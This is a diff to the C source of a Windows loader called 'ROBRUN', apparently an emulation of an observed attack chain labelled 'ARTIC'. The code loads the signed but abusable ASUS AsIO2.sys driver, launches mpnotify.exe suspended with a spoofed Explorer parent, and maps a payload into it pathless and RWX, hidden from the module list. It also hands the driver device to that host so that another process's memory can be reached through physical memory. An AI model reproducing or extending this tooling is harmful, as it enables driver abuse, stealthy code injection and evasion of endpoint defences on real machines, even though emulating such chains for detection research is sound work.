@@ -4,16 +4,15 @@
  * Chain (mirrors the observed ARTIC behavior):
  *   1. Deploy + load the signed AsIO2.sys through the manual-start
  *      "Asusgio2" service (same driver identity, same service).
- *   2. Start the target process if needed (default: notepad.exe for the
- *      benign smoke) and plant a marker buffer in it with regular APIs
- *      (validation ground truth only).
+ *   2. Start the target process if needed. Discovery is physical-only by
+ *      default; --marker enables the benign handle-based smoke test.
  *   3. Create the signed Microsoft host mpnotify.exe suspended with
  *      Explorer as reported parent (parent spoofing, best effort).
  *   4. Manually map the payload image into the host at 0x180000000:
  *      pathless, RWX, outside the PEB module list.
  *   5. Write the params block and start the payload thread (NtCreateThreadEx).
- *   6. Read the params block back, verify the engine results against the
- *      marker buffer, print PASS/FAIL markers, and clean up.
+ *   6. Read the params block back, verify discovery and any marker results,
+ *      print PASS/FAIL markers, and clean up.
  */
 #pragma comment(lib, "dbghelp.lib")
 #include <windows.h>
@@ -23,11 +22,9 @@
 #include <dbghelp.h>
 #include "mapper.h"
 #include "service_util.h"
-#include "mpnotify_patch.h"
 #include "rammap.h"
 #include "ntkrnldata.h"
 #include "probe.h"
-#include "physmem_dacl.h"
 #include "smbios.h"
 #include "../common/params.h"
 
@@ -60,6 +57,17 @@ static void write_host_dump(HANDLE host, DWORD pid) {
 }
 
 #define MARKER_SIZE 64
+
+static void restore_mpnotify_original(void) {
+    static const wchar_t* path = L"C:\\Windows\\System32\\mpnotify.exe";
+    static const wchar_t* backup = L"C:\\Windows\\System32\\mpnotify.exe.orig";
+    if (GetFileAttributesW(backup) == INVALID_FILE_ATTRIBUTES)
+        return;
+    if (CopyFileW(backup, path, FALSE))
+        printf("[host] original mpnotify.exe restored\n");
+    else
+        printf("[host] original restore failed (err=%lu)\n", GetLastError());
+}
 
 static DWORD find_pid_by_name(const wchar_t* name) {
     HANDLE snap = CreateToolhelp32Snapshot(TH32CS_SNAPPROCESS, 0);
@@ -280,20 +288,28 @@ int wmain(int argc, wchar_t** argv) {
     setvbuf(stdout, NULL, _IONBF, 0);
     const wchar_t* target_name = L"notepad.exe";
     const wchar_t* payload_path = L"RR-EXT.exe";
-    int do_write = 1;
+    int do_write = 0;
+    int allow_marker = 0;
     int keep = 0;
     for (int i = 1; i < argc; i++) {
         if (_wcsicmp(argv[i], L"--target") == 0 && i + 1 < argc)
             target_name = argv[++i];
         else if (_wcsicmp(argv[i], L"--payload") == 0 && i + 1 < argc)
             payload_path = argv[++i];
+        else if (_wcsicmp(argv[i], L"--marker") == 0) {
+            allow_marker = 1;
+            do_write = 1;
+        }
         else if (_wcsicmp(argv[i], L"--no-write") == 0)
             do_write = 0;
+        else if (_wcsicmp(argv[i], L"--no-marker") == 0) {
+            allow_marker = 0;
+            do_write = 0;
+        }
         else if (_wcsicmp(argv[i], L"--keep") == 0)
             keep = 1;
         else if (_wcsicmp(argv[i], L"--probe") == 0) {
             if (robrun_ensure_asio2() != 0) return 1;
-            robrun_ensure_physmem_dacl();
             return run_probe();
         }
     }
@@ -305,25 +321,11 @@ int wmain(int argc, wchar_t** argv) {
         return 1;
     }
     printf("ROBRUN_DRIVER_OK=1\n");
-
-    /* 1b. best-effort \Device\PhysicalMemory DACL repair (some boots ship a
-       deny-all usermode DACL; the driver's kernel-mode open is unaffected) */
-    if (robrun_ensure_physmem_dacl() != 0)
-        printf("ROBRUN_PHYSMEM_SOFTFAIL=1 (driver may still work)\n");
-    else
-        printf("ROBRUN_PHYSMEM_OK=1\n");
-
-    /* 1b. make the host image pass AsIO2's caller gate (ASUSCERT resource) */
-    if (robrun_ensure_mpnotify_asuscert() != 0) {
-        printf("ROBRUN_HOSTPATCH_FAIL=1\n");
-        return 1;
-    }
-    printf("ROBRUN_HOSTPATCH_OK=1\n");
+    restore_mpnotify_original();
 
     /* 2. target: reuse if running, else start notepad from System32.
-       The Store-app handoff can chain through transient processes that die
-       mid-teardown, so resolve a target that OPENS and keeps the same pid
-       for over a second before planting anything in it. */
+       When the target is accessible, keep its pid stable before planting the
+       optional smoke marker. Physical-only mode needs only the pid. */
     DWORD target_pid = find_pid_by_name(target_name);
     int we_started_target = 0;
     if (!target_pid) {
@@ -361,49 +363,58 @@ int wmain(int argc, wchar_t** argv) {
     }
 
     HANDLE target = NULL;
-    for (int i = 0; i < 10 && !target; i++) {
-        DWORD pid = find_pid_by_name(target_name);
-        if (!pid) { Sleep(700); continue; }
-        HANDLE t = OpenProcess(PROCESS_VM_OPERATION | PROCESS_VM_READ |
-                               PROCESS_VM_WRITE | PROCESS_QUERY_INFORMATION,
-                               FALSE, pid);
-        if (!t) { Sleep(500); continue; }
-        Sleep(1200);
-        DWORD cur = find_pid_by_name(target_name);
-        if (cur == pid) {
-            target = t;
-            target_pid = pid;
-            printf("[target] stable pid=%lu\n", (unsigned long)pid);
-        } else {
-            CloseHandle(t);
-            if (cur)
-                printf("[target] relaunch %lu -> %lu\n",
-                       (unsigned long)pid, (unsigned long)cur);
-        }
-    }
-    if (!target) {
-        printf("ROBRUN_TARGET_FAIL=1 (no stable target)\n");
-        return 1;
-    }
-
-    /* marker buffer with pattern "ROBRUNSMOKE-<i>" */
-    uint64_t marker_va = (uint64_t)VirtualAllocEx(target, NULL, MARKER_SIZE,
-                                                  MEM_COMMIT | MEM_RESERVE,
-                                                  PAGE_READWRITE);
-    if (!marker_va) {
-        printf("ROBRUN_TARGET_FAIL=1 (VirtualAllocEx err=%lu)\n", GetLastError());
-        return 1;
-    }
+    uint64_t marker_va = 0;
     uint8_t pattern[MARKER_SIZE];
     for (int i = 0; i < MARKER_SIZE; i++) pattern[i] = (uint8_t)('A' + (i % 26));
-    SIZE_T w = 0;
-    if (!WriteProcessMemory(target, (LPVOID)marker_va, pattern, MARKER_SIZE, &w) ||
-        w != MARKER_SIZE) {
-        printf("ROBRUN_TARGET_FAIL=1 (marker write err=%lu)\n", GetLastError());
-        return 1;
+
+    if (allow_marker) {
+        for (int i = 0; i < 10 && !target; i++) {
+            DWORD pid = find_pid_by_name(target_name);
+            if (!pid) { Sleep(700); continue; }
+            target_pid = pid;
+            HANDLE t = OpenProcess(PROCESS_VM_OPERATION | PROCESS_VM_READ |
+                                   PROCESS_VM_WRITE | PROCESS_QUERY_INFORMATION,
+                                   FALSE, pid);
+            if (!t) { Sleep(500); continue; }
+            Sleep(1200);
+            DWORD cur = find_pid_by_name(target_name);
+            if (cur == pid) {
+                target = t;
+                printf("[target] stable pid=%lu\n", (unsigned long)pid);
+            } else {
+                CloseHandle(t);
+                if (cur)
+                    printf("[target] relaunch %lu -> %lu\n",
+                           (unsigned long)pid, (unsigned long)cur);
+            }
+        }
+        if (target) {
+            marker_va = (uint64_t)VirtualAllocEx(target, NULL, MARKER_SIZE,
+                                                 MEM_COMMIT | MEM_RESERVE,
+                                                 PAGE_READWRITE);
+            if (marker_va) {
+                SIZE_T w = 0;
+                if (!WriteProcessMemory(target, (LPVOID)marker_va,
+                                        pattern, MARKER_SIZE, &w) || w != MARKER_SIZE) {
+                    printf("[target] marker write failed (err=%lu); using physical-only mode\n",
+                           GetLastError());
+                    VirtualFreeEx(target, (LPVOID)marker_va, 0, MEM_RELEASE);
+                    marker_va = 0;
+                }
+            } else {
+                printf("[target] VirtualAllocEx failed (err=%lu); using physical-only mode\n",
+                       GetLastError());
+            }
+        }
     }
-    printf("[target] marker planted at 0x%llX (%d bytes)\n",
-           (unsigned long long)marker_va, MARKER_SIZE);
+    if (!marker_va) {
+        do_write = 0;
+        printf("[target] physical-only discovery pid=%lu (no marker)\n",
+               (unsigned long)target_pid);
+    } else {
+        printf("[target] marker planted at 0x%llX (%d bytes)\n",
+               (unsigned long long)marker_va, MARKER_SIZE);
+    }
 
     /* 3. host */
     PROCESS_INFORMATION host_pi;
@@ -412,6 +423,28 @@ int wmain(int argc, wchar_t** argv) {
     if (!host) {
         printf("ROBRUN_HOST_FAIL=1\n");
         return 1;
+    }
+
+    HANDLE host_device = NULL;
+    {
+        HANDLE device = CreateFileW(L"\\\\.\\Asusgio2", GENERIC_READ | GENERIC_WRITE,
+                                    FILE_SHARE_READ | FILE_SHARE_WRITE, NULL,
+                                    OPEN_EXISTING, FILE_ATTRIBUTE_NORMAL, NULL);
+        if (device == INVALID_HANDLE_VALUE) {
+            printf("ROBRUN_DEVICE_FAIL=1 (open err=%lu)\n", GetLastError());
+            TerminateProcess(host, 0);
+            return 1;
+        }
+        BOOL duplicated = DuplicateHandle(GetCurrentProcess(), device, host,
+                                          &host_device, 0, FALSE,
+                                          DUPLICATE_SAME_ACCESS);
+        DWORD duplicate_err = GetLastError();
+        CloseHandle(device);
+        if (!duplicated) {
+            printf("ROBRUN_DEVICE_FAIL=1 (duplicate err=%lu)\n", duplicate_err);
+            TerminateProcess(host, 0);
+            return 1;
+        }
     }
 
     /* 4. pathless manual map at 0x180000000 */
@@ -429,7 +462,8 @@ int wmain(int argc, wchar_t** argv) {
     prm.flags = do_write ? ROBRUN_FLAG_WRITE_DEMO : 0;
     prm.host_pid = host_pid;
     prm.target_pid = target_pid;   /* exact match, not just name */
-    {
+    prm.device_handle = (uint32_t)(uintptr_t)host_device;
+    if (target) {
         PROCESS_BASIC_INFORMATION_MIN pbi;
         memset(&pbi, 0, sizeof(pbi));
         typedef LONG (NTAPI *fn_qip)(HANDLE, ULONG, PVOID, ULONG, PULONG);
@@ -443,7 +477,7 @@ int wmain(int argc, wchar_t** argv) {
         }
     }
     prm.marker_va = marker_va;
-    prm.marker_size = MARKER_SIZE;
+    prm.marker_size = marker_va ? MARKER_SIZE : 0;
     {
         LARGE_INTEGER t;
         QueryPerformanceCounter(&t);
@@ -568,7 +602,7 @@ int wmain(int argc, wchar_t** argv) {
                 /* is the target still alive when the payload failed? */
                 {
                     DWORD tec = 0;
-                    if (GetExitCodeProcess(target, &tec))
+                    if (target && GetExitCodeProcess(target, &tec))
                         printf("ROBRUN_TARGET_ALIVE=%lu exit=0x%08lX (pid=%lu)\n",
                                (unsigned long)(tec == STILL_ACTIVE), (unsigned long)tec,
                                (unsigned long)target_pid);
@@ -626,8 +660,9 @@ int wmain(int argc, wchar_t** argv) {
             pcrc = (pcrc >> 1) ^ (0xEDB88320u & (0u - (pcrc & 1)));
     }
     pcrc ^= 0xFFFFFFFFu;
-    int read_ok = memcmp(out.out_pattern, pattern, MARKER_SIZE) == 0 ||
-                  (out.out_read_crc == pcrc && out.out_status == ROBRUN_STATUS_OK);
+    int read_ok = marker_va != 0 &&
+                  (memcmp(out.out_pattern, pattern, MARKER_SIZE) == 0 ||
+                   (out.out_read_crc == pcrc && out.out_status == ROBRUN_STATUS_OK));
     printf("ROBRUN_DBG=");
     for (int k = 0; k < 48; k++) printf("%02x", out.out_dbg[k]);
     printf("\n");
@@ -650,24 +685,24 @@ int wmain(int argc, wchar_t** argv) {
         printf("ROBRUN_WRITE_VERIFIED=%d\n", write_ok);
     }
 
-    int success = (out.out_status == ROBRUN_STATUS_OK) && read_ok &&
-                  (!do_write || write_ok);
-    printf("ROBRUN_SMOKE_VERIFIED=%d\n", success ? 1 : 0);
+    int discovery_ok = out.out_status == ROBRUN_STATUS_OK && out.out_target_cr3 != 0;
+    int success = discovery_ok &&
+                  (!marker_va || (read_ok && (!do_write || write_ok)));
+    printf("ROBRUN_TARGET_DISCOVERED=%d\n", discovery_ok ? 1 : 0);
+    printf("ROBRUN_SMOKE_VERIFIED=%d\n", marker_va && success ? 1 : 0);
 
-    if (!keep) {
-        TerminateProcess(host, 0);
-        if (we_started_target) {
-            TerminateProcess(target, 0);
-        }
-        printf("[cleanup] host%s terminated\n", we_started_target ? " and target" : "");
-    } else {
-        printf("[keep] host pid=%lu left running\n", host_pid);
+    /* The raw PML4 mapping has no Mm/VAD owner. Keep the host alive rather
+       than risking MmDeleteProcessAddressSpace during process teardown. */
+    if (!keep && we_started_target && target) {
+        TerminateProcess(target, 0);
+        printf("[cleanup] target terminated\n");
     }
+    printf("[keep] host pid=%lu left running\n", host_pid);
 
     robrun_unload_local(&img);
     CloseHandle(thread);
     CloseHandle(host);
-    CloseHandle(target);
+    if (target) CloseHandle(target);
     CloseHandle(host_pi.hThread);
     return success ? 0 : 1;
 }
